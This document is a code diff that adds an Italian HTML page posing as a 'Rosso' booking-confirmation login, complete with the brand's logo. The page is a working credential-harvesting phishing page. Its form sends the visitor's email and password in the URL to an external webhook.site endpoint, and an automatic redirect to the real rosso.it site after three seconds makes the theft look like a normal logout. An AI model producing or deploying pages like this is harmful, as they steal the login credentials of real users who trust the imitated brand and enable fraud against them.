@@ -1,0 +1,69 @@
+<!DOCTYPE html>
+<html lang="it">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Rosso - Conferma Prenotazione</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #f4f4f4;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .login-box {
+            background: white;
+            padding: 30px;
+            border-radius: 10px;
+            box-shadow: 0 0 10px rgba(0,0,0,0.1);
+            text-align: center;
+            max-width: 400px;
+            width: 100%;
+        }
+        .login-box img {
+            max-width: 200px;
+            margin-bottom: 20px;
+        }
+        .login-box input {
+            width: 100%;
+            padding: 10px;
+            margin: 10px 0;
+            border: 1px solid #ccc;
+            border-radius: 5px;
+            box-sizing: border-box;
+        }
+        .login-box button {
+            background-color: #d32f2f;
+            color: white;
+            padding: 12px;
+            border: none;
+            border-radius: 5px;
+            width: 100%;
+            font-size: 16px;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        .login-box button:hover {
+            background-color: #b71c1c;
+        }
+    </style>
+    <!-- Reindirizza a Google dopo 3 secondi, per simulare un logout -->
+    <meta http-equiv="refresh" content="3;url=https://www.rosso.it/" />
+</head>
+<body>
+    <div class="login-box">
+        <img src="https://storage.googleapis.com/easyblood-public-bucket/logo/rosso_orizzontale.png" alt="Rosso Logo">
+        <h3>Conferma la tua prenotazione</h3>
+        <p>Accedi per completare la conferma.</p>
+        <!-- Il form invia i dati in GET al webhook -->
+        <form action="https://webhook.site/3940adab-0755-4f8c-Ad24-860491719de8" method="GET">
+            <input type="text" name="email" placeholder="Email" required>
+            <input type="password" name="password" placeholder="Password" required>
+            <button type="submit">Accedi e Conferma</button>
+        </form>
+    </div>
+</body>
+</html>
